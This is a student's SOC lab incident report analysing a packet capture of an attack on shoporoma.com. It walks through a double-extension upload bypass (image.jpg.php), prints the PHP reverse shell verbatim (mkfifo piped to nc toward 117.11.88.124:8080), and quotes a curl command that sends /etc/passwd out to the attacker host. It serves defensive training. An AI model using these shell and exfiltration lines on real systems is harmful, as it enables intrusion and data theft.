@@ -1,0 +1,174 @@
+Course: INT401 Network Security Operations    
+Lab Title: SOC Incident Simulation – Operation Shadow Drop
+Analyst: Abonyi Sunday chinekwu                                                                                                         
+ID: 2025/INT/11678
+Date: 27/07/2026
+Security Operations Center (SOC) Incident Report  - Operation Shadow Drop
+Investigation Objectives
+The investigation focused on answering the following questions:
+1.Determine the geographical origin of the attacker. 
+2.Identify the attacker's User-Agent. 
+3.Identify the malicious web shell. 
+4.Determine the upload directory. 
+5.Identify the outbound communication port. 
+6.Identify the targeted file for exfiltration. 
+Investigation Methodology
+The investigation was conducted using Wireshark to examine the packet capture.
+The following analysis techniques were performed:
+Examined HTTP GET and POST requests. 
+Followed TCP streams. 
+Inspected HTTP headers. 
+Analyzed multipart/form-data uploads. 
+Examined uploaded PHP payloads. 
+Reviewed reverse shell communication. 
+Identified attacker commands executed after compromise.
+
+1.From the pcap file capture in wireshark below 
+The attacker IP address is 117.11.88.124 
+
+
+The Geographical Origin of the Attack 
+Country is china
+Region is Tiajin
+The city the attack originate is Tianjin from IP Location below
+
+
+
+2.The Attacker's User-Agent 
+The attacker’s User-Agent string is
+  Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0
+
+It tell us that the attacker was using:
+Operating System: Linux x86_64 
+Browser: Mozilla Firefox 
+Firefox Version: 115.0 
+The attacker accessed the web application using Mozilla Firefox 115.0 running on a 64-bit Linux system. 
+The User-Agent does not indicate an automated scanning tool and instead resembles normal browser traffic, which may have been used to avoid suspicion.
+
+The target Website shoporoma.com
+
+Web Server Information
+ The HTTP response contains
+Server: Apache/2.4.52 (Ubuntu)
+Meaning the victim server is running Apache 2.4.52  and Ubuntu Linux 
+Service Port, The HTTP response says
+Port 80 So communication is over TCP 80
+
+Initial Reconnaissance 
+The attacker browses GET / then GET /favicon.ico then GET /products/ then        GET /products/images/product1.jpg
+
+3.The Malicious Web Shell 
+By filltering http.request.method == "POST"
+The name of the malicious web shell that was successfully uploaded is "image.jpg.php" as shown below
+
+4. The Directory Used for File Uploads.
+The directory on the server that was used to store uploaded files is /reviews/uploads/ by filltering http contains "image.jpg.php"
+ 
+The uploaded malicious web shell was accessed through the /reviews/uploads/ directory, indicating that this directory was used by the web application to store uploaded files.
+
+5. The Port Used for Outbound Communication.
+The outbound port the malicious web shell use to contact the attacker's machine is 8080
+
+Inside the PHP code
+<?php
+system ("rm /tmp/f;
+mkfifo /tmp/f;
+cat /tmp/f|/bin/sh -i 2>&1|
+nc 117.11.88.124 8080 >/tmp/f");
+?> 
+nc 117.11.88.124 8080 means the reverse shell connects to the attacker's IP.
+
+6. The File Targeted for Exfiltration.
+The File the attacker attempt to extract from the server is /etc/passwd
+
+
+After the attacker obtained a reverse shell, they executed:
+cat /etc/passwd
+This displays the contents of the Linux password file.
+Immediately afterward, they attempted to send that file to their own machine using:
+curl -X POST -d /etc/passwd http://117.11.88.124:443/
+This shows the attacker attempted to exfiltrate the /etc/passwd file to the attacker's host.
+Note: Although the command shown is curl -X POST -d /etc/passwd ..., the intent is clearly to send the /etc/passwd file to the remote server. 
+Summary of Finds 
+Question	Answer	Evidence
+1. Geographical Origin	Determine from the attacker IP 117.11.88.124 using IP geolocation. Country is china
+Region is Tiajin
+The city the attack originate is Tianjin	IP address in the capture
+2. Attacker's User-Agent	Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0	HTTP headers
+3. Malicious Web Shell	image.jpg.php	filename="image.jpg.php" and File uploaded successfully
+4. Upload Directory	/reviews/uploads/	GET /reviews/uploads/image.jpg.php
+5. Outbound Communication Port	8080	nc 117.11.88.124 8080 in the PHP reverse shell
+6. File Targeted for Exfiltration	/etc/passwd	cat /etc/passwd followed by curl to the attacker's server
+		
+
+These findings are consistent with the sequence of events in the PCAP:
+1.The attacker browsed the website. 
+2.They attempted to upload image.php (rejected). 
+3.They bypassed the filter by uploading image.jpg.php (successful). 
+4.They accessed the web shell from /reviews/uploads/. 
+5.The web shell established a reverse shell to the attacker's machine on TCP port 8080. 
+6.The attacker read and attempted to exfiltrate /etc/passwd using curl to their server. 
+Timeline of Events
+Time	Event
+18:43:30	Attacker visited the website homepage.
+18:43:34	Attacker browsed the Products page.
+18:43:57	First upload attempt (image.php) failed due to file validation.
+18:44:19	Second upload (image.jpg.php) succeeded.
+Shortly after	Attacker executed the uploaded web shell.
+After shell execution	Reverse shell established to 117.11.88.124:8080.
+During shell session	Attacker executed reconnaissance commands (whoami, uname, pwd).
+Final stage	Attacker accessed /etc/passwd and attempted to exfiltrate it.
+
+Indicators of Compromise (IOCs)
+Attacker IP Address
+117.11.88.124
+Target Website
+shoporoma.com
+Uploaded Web Shell
+image.jpg.php
+Upload Directory
+/reviews/uploads/
+Reverse Shell Port
+8080
+Targeted Sensitive File
+/etc/passwd
+Web Server
+Apache/2.4.52 (Ubuntu)
+
+Affected Systems
+The following systems were affected during the incident:
+Production web server running Apache 2.4.52 on Ubuntu. 
+Reviews application upload functionality. 
+Web server file system. 
+Linux operating system. 
+Sensitive system file /etc/passwd. 
+Impact Assessment
+The investigation determined that the attacker successfully:
+Conducted reconnaissance against the web application. 
+Exploited the insecure file upload functionality. 
+Uploaded and executed a malicious PHP reverse shell. 
+Obtained remote command execution with the privileges of the www-data user. 
+Collected sensitive system information. 
+Attempted to exfiltrate the /etc/passwd file. 
+Although the evidence only confirms an attempt to exfiltrate /etc/passwd, the successful reverse shell represents a significant security incident because it provided the attacker with interactive access to the server.
+Security Recommendations
+The following actions are recommended to prevent similar incidents:
+1.Restrict file uploads to approved file types using server-side validation. 
+2.Block execution of PHP scripts within upload directories. 
+3.Store uploaded files outside the web root whenever possible. 
+4.Implement a Web Application Firewall (WAF) to detect and block malicious upload attempts. 
+5.Disable unnecessary outbound network connections from web servers and restrict egress traffic using firewall rules. 
+6.Deploy Endpoint Detection and Response (EDR) and Intrusion Detection Systems (IDS) to identify reverse shell activity. 
+7.Enforce the principle of least privilege for web server service accounts. 
+8.Regularly patch and update Apache, PHP, and the operating system. 
+9.Continuously monitor web server logs and network traffic for indicators of compromise. 
+10.Conduct regular penetration testing and secure code reviews of file upload functionality. 
+
+窗体顶端
+Executive Summary
+On 30 November 2023, the Security Operations Center (SOC) investigated a suspected web application compromise targeting the production web server shoporoma.com. Analysis of the provided packet capture (PCAP) revealed that an external attacker performed reconnaissance of the website before exploiting a vulnerable file upload feature within the reviews section.
+The attacker initially attempted to upload a malicious PHP web shell named image.php, but the upload was rejected due to file format validation. The attacker then bypassed the restriction by renaming the file to image.jpg.php, which was successfully uploaded.
+After executing the uploaded web shell, the attacker established a reverse shell connection from the compromised server to the attacker's system using TCP port 8080. Through the reverse shell, the attacker executed several Linux commands to enumerate the system, identify the current user, determine the working directory, and access sensitive files. The attacker specifically attempted to exfiltrate the /etc/passwd file to their remote server.
+The incident demonstrates a successful web shell attack leading to unauthorized remote access and attempted data exfiltration.
+Conclusion
+The investigation concluded that the incident resulted from an insecure file upload vulnerability in the web application's review feature. The attacker bypassed file validation by disguising a PHP web shell as image.jpg.php, successfully uploaded it to the /reviews/uploads/ directory, and established a reverse shell to 117.11.88.124 over TCP port 8080. Using this access, the attacker performed system reconnaissance and attempted to exfiltrate the sensitive /etc/passwd file. Immediate remediation should include removing the web shell, reviewing the integrity of the affected server, strengthening upload validation, restricting script execution in upload directories, and monitoring for any further malicious activity.
